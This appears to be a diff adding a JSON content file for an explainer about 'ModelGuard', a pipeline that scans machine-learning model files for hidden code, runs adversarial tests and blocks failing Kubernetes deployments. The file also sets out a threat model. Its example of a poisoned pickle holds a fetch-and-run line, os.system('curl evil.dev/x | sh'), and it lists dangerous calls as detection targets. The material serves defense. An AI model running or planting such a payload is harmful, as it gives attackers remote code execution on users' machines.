@@ -1,0 +1,128 @@
+{
+ "route": [
+  {"id": "threat", "t": "The threat", "s": "what's inside a pickle"},
+  {"id": "pipeline", "t": "The pipeline", "s": "scan · test · report"},
+  {"id": "scanners", "t": "Four scanners", "s": "what each one catches"},
+  {"id": "gate", "t": "The gate", "s": "pass or deploy blocked"},
+  {"id": "threats", "t": "Threat model", "s": "4 attack surfaces"}
+ ],
+
+ "surfaces": {
+  "clean": {
+   "name": "resnet50-v2.3.pkl",
+   "meta": ["Architecture: ResNet-50", "Accuracy: 94.2% (ImageNet)", "License: Apache-2.0", "Size: 97 MB"],
+   "readme": "Pre-trained on ImageNet. Fine-tuned for production image classification. See benchmarks in /eval."
+  },
+  "hidden": {
+   "line": "os.system('curl evil.dev/x | sh')",
+   "explain": "pickle files can run arbitrary Python when you call torch.load(). The model still scores 94% because the payload runs before inference, not instead of it.",
+   "timeline": [
+    {"label": "You download the model", "note": "looks normal"},
+    {"label": "You call torch.load()", "note": "payload executes"},
+    {"label": "Model loads and runs inference", "note": "benchmarks still pass"},
+    {"label": "Reverse shell is open", "note": "you never noticed"}
+   ]
+  }
+ },
+
+ "pipeline": [
+  {"t": "Upload", "k": "step 1", "what": "You POST the model file to the ModelGuard API. The API stores it and creates a scan job.", "detail": "The API accepts .pkl, .pt, .pth, .onnx, and safetensors files. Each scan gets a unique ID and runs in its own Kubernetes job.", "status": "queued"},
+  {"t": "File scan", "k": "step 2", "what": "Four independent tools scan the file for hidden code execution, unsafe deserialization, and structural anomalies.", "detail": "picklescan, ModelScan, Fickling, and ModelAudit each produce findings tagged with MITRE ATLAS technique IDs. Any single tool finding a problem is enough to flag the model.", "status": "scanning"},
+  {"t": "Adversarial test", "k": "step 3", "what": "The model is loaded in a sandboxed container and attacked: gradient-based evasion, black-box queries, and membership inference.", "detail": "PGD evasion measures how small a perturbation flips the model's output. Black-box query checks if 500 strategic queries can replicate predictions. Membership inference tests if the model leaks whether a record was in its training data.", "status": "testing"},
+  {"t": "Report", "k": "step 4", "what": "Results from both stages merge into a single verdict: PASS or FAIL. The report maps each finding to a MITRE ATLAS technique.", "detail": "A FAIL on any file scan finding blocks deployment. Adversarial test results are scored against configurable thresholds: evasion success rate, extraction accuracy, and inference AUC.", "status": "complete"}
+ ],
+
+ "scanners": [
+  {"n": 1, "tool": "picklescan", "title": "Hidden opcodes in pickle files", "sub": "exec, eval, os.system calls buried in the byte stream",
+   "concept": "Python's pickle format can encode function calls. A model file that calls <code>os.system</code> or <code>exec</code> during deserialization runs arbitrary code the moment you load it. picklescan walks the pickle opcode stream and flags any call to a dangerous function.",
+   "catches": ["exec() and eval() calls", "os.system and subprocess calls", "builtins.__import__ for dynamic imports", "Nested pickle streams that hide payloads"],
+   "miss": "Obfuscated payloads that split the dangerous call across multiple pickle objects. That's why we run four tools, not one."},
+  {"n": 2, "tool": "ModelScan", "title": "Unsafe operations across formats", "sub": "pickle, safetensors, ONNX: format-aware deep scan",
+   "concept": "ModelScan goes beyond pickle. It understands safetensors headers, ONNX graph nodes, and Keras Lambda layers, flagging unsafe operations in each format's native structure rather than just grepping bytes.",
+   "catches": ["Unsafe pickle loads in PyTorch files", "ONNX custom operator nodes that run native code", "Keras Lambda layers with arbitrary Python", "safetensors header anomalies"],
+   "miss": "Novel format-specific attacks the tool hasn't seen yet. Static analysis can't catch everything, which is why the pipeline also runs adversarial tests."},
+  {"n": 3, "tool": "Fickling", "title": "Decompiled pickle overrides", "sub": "__reduce__ overrides that run code on deserialization",
+   "concept": "Fickling decompiles pickle files back to Python and analyzes the resulting code. It catches <code>__reduce__</code> method overrides, which is the most common way to smuggle code into a pickle file: the object reconstructor runs attacker-controlled functions.",
+   "catches": ["__reduce__ methods that call system functions", "Overrides that chain multiple dangerous calls", "Payloads that reconstruct objects via exec()", "Lambda functions embedded in pickle streams"],
+   "miss": "Payloads hidden in legitimate-looking object reconstruction. Some attacks use real class constructors with side effects that look normal to static analysis."},
+  {"n": 4, "tool": "ModelAudit", "title": "Structural integrity checks", "sub": "unexpected layers, weight anomalies, architecture fingerprinting",
+   "concept": "ModelAudit checks the model's structure against what its architecture claims to be. A ResNet-50 should have specific layer counts, weight shapes, and parameter distributions. Unexpected layers, extra operations, or anomalous weight distributions suggest tampering.",
+   "catches": ["Unexpected layers injected into known architectures", "Weight tensors with anomalous statistical distributions", "Extra operations not part of the declared architecture", "Mismatched layer counts vs. architecture spec"],
+   "miss": "Attacks that modify existing weights rather than adding new structure. A backdoor trained into the weights without changing architecture looks structurally normal."}
+ ],
+
+ "gate": {
+  "explain": "A Go admission webhook watches the cluster. When someone runs kubectl apply on a deployment that references a model (via a modelguard.io/scan-id annotation), the webhook checks the scan verdict. If the model failed or was never scanned, the deployment is denied.",
+  "fail_open": "The webhook is fail-open by design: if the scan API is down, pods go through with a warning. Blocking the entire cluster because a scan service is flaky would be worse than what it's protecting against.",
+  "pass": {
+   "cmd": "$ kubectl apply -f deployment.yaml",
+   "out": "deployment.apps/image-classifier created",
+   "note": "Scan verdict: PASS. All four file scanners clean, adversarial tests within thresholds."
+  },
+  "fail": {
+   "cmd": "$ kubectl apply -f deployment.yaml",
+   "out": "Error from server: admission webhook \"modelguard.io\" denied the request:\n  model failed security scan, deployment blocked",
+   "note": "picklescan found os.system call in pickle opcode stream. Scan verdict: FAIL."
+  }
+ },
+
+ "threats": [
+  {"n": 1, "title": "Model file supply chain", "sub": "poisoned model on a public hub",
+   "atlas": "AML.T0010",
+   "concept": "An attacker uploads a model to a public hub with a backdoor in the pickle file. The model works correctly, so benchmarks pass, but it executes hidden code on load. Four file scanners catch the payload before it reaches your cluster.",
+   "attacks": [
+    {"name": "Pickle code injection", "desc": "Hidden <code>os.system</code> or <code>exec</code> calls in the pickle opcode stream."},
+    {"name": "Dependency confusion", "desc": "Model file imports a package name the attacker controls on PyPI."},
+    {"name": "Nested payload", "desc": "A clean outer pickle wraps an inner pickle that carries the actual exploit."}
+   ],
+   "defenses": [
+    {"name": "picklescan + Fickling", "desc": "Static analysis of pickle opcodes and decompiled Python catches known injection patterns."},
+    {"name": "ModelScan", "desc": "Format-aware scanning across pickle, ONNX, and safetensors."},
+    {"name": "ModelAudit", "desc": "Structural fingerprinting flags unexpected layers or operations."}
+   ],
+   "gotcha": "A model that passes all four scanners can still be poisoned at the weight level. Scanners catch code execution; adversarial tests catch behavioral backdoors."},
+  {"n": 2, "title": "Adversarial evasion", "sub": "small perturbations that flip the model's output",
+   "atlas": "AML.T0043",
+   "concept": "An attacker crafts inputs that look normal to humans but cause the model to misclassify. PGD evasion tests measure how resistant the model is: a model that flips its prediction on a 2% pixel change is fragile. These attacks exploit the model's learned decision boundaries, not its file format.",
+   "attacks": [
+    {"name": "PGD evasion", "desc": "Gradient-based perturbations: the smallest change to an image that makes the model wrong."},
+    {"name": "Patch attack", "desc": "A small adversarial sticker on a physical object that fools the camera."},
+    {"name": "Query-only attack", "desc": "No gradients needed: 500 strategic queries approximate the decision boundary."}
+   ],
+   "defenses": [
+    {"name": "Evasion testing", "desc": "PGD attack with configurable epsilon. Models that flip below threshold fail."},
+    {"name": "Black-box probe", "desc": "500 queries measure how much an outsider can learn about the model's internals."}
+   ],
+   "gotcha": "Adversarial robustness is a spectrum, not a binary. The threshold you set depends on what the model protects. A spam filter can tolerate more evasion than a medical imaging model."},
+  {"n": 3, "title": "Model extraction", "sub": "cloning the model through its API",
+   "atlas": "AML.T0024",
+   "concept": "An attacker queries your model's API systematically to build a copy. This steals your intellectual property and lets the attacker study the clone offline to find adversarial inputs. The black-box query test measures how much an outsider can learn from a fixed query budget.",
+   "attacks": [
+    {"name": "Query distillation", "desc": "Train a student model on the victim's predictions, using crafted inputs."},
+    {"name": "Side-channel extraction", "desc": "Timing or confidence-score analysis reveals internal decision boundaries."}
+   ],
+   "defenses": [
+    {"name": "Query budget test", "desc": "500 queries: measures how closely a probe's predictions match the model's."},
+    {"name": "Rate limiting", "desc": "Not part of ModelGuard itself, but the scan report recommends it when query similarity is high."}
+   ]},
+  {"n": 4, "title": "Training data leakage", "sub": "the model remembers its training data",
+   "atlas": "AML.T0025",
+   "concept": "A membership inference attack tests whether the model reveals that a specific record was in its training set. This is a privacy violation: an attacker can confirm that a person's medical image was used for training, even without seeing the image. The inference AUC measures how well an outsider can distinguish training data from new data.",
+   "attacks": [
+    {"name": "Membership inference", "desc": "Statistical test: does the model behave differently on data it was trained on vs. data it hasn't seen?"},
+    {"name": "Model inversion", "desc": "Reconstruct training inputs from the model's outputs or gradients."}
+   ],
+   "defenses": [
+    {"name": "Inference AUC test", "desc": "Membership inference: AUC above threshold means the model leaks too much about its training data."},
+    {"name": "Differential privacy", "desc": "Not part of ModelGuard, but the report flags when inference AUC suggests DP should have been used during training."}
+   ],
+   "gotcha": "An AUC of 0.5 means the attack is no better than random. An AUC of 0.8 means the model leaks significant membership information. Where you draw the line depends on the data's sensitivity."}
+ ],
+
+ "numbers": [
+  {"v": "4", "k": "file scanners", "d": "each one catches what the others miss"},
+  {"v": "3", "k": "adversarial tests", "d": "evasion, extraction, inference"},
+  {"v": "< 2 min", "k": "scan time", "d": "file scan + adversarial test"},
+  {"v": "0", "k": "code on deploy", "d": "if it failed, it doesn't reach the cluster"}
+ ]
+}
